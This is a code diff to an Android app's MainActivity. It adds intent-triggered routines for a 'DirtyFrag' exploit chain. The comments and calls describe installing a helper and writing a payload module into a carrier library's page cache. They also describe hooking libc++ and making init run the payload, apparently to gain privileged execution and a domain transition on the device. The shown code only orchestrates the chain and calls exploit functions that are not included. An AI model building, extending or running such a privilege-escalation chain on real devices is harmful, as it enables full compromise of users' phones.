@@ -305,6 +305,34 @@ class MainActivity : ComponentActivity() {
         // vendor_file.  Bytes back = exec + domain transition + vendor open all
         // worked.
         //   am start ... --ez dfbridge true
+        // Read-only re-probe: is the module still in the carrier's page cache?
+        //   am start ... --ez dfread true
+        if (b.getBoolean("dfread", false)) {
+            Thread {
+                val c = DirtyFrag.bridgeRead(this)
+                runOnUiThread { log(c) }
+            }.start()
+        }
+        // Steps 2+3+4 in one go: install helper, write the module, then make
+        // init call sentry within a second or two of the write, so the carrier's
+        // pages cannot be reclaimed in between.
+        //   am start ... --ez dfchain true
+        if (b.getBoolean("dfchain", false)) {
+            Thread {
+                val a = DirtyFrag.bridgeInstall(this)
+                val d = DirtyFrag.bridgeWriteCarrier(this)
+                // The hook must go in after the module is in place: the payload
+                // opens the carrier the moment init calls sentry, and a page
+                // that was reclaimed in between would come back as the original
+                // .so.
+                val h = DirtyFrag.hookLibcxxStage2(this)
+                val t0 = System.currentTimeMillis()
+                DirtyFrag.spawnOrphan()
+                Thread.sleep(4000)
+                val line = "df-chain: triggered, waited ${System.currentTimeMillis() - t0} ms"
+                runOnUiThread { log("$a\n$d\n$h\n$line") }
+            }.start()
+        }
         if (b.getBoolean("dfbridge", false)) {
             Thread {
                 val a = DirtyFrag.bridgeInstall(this)
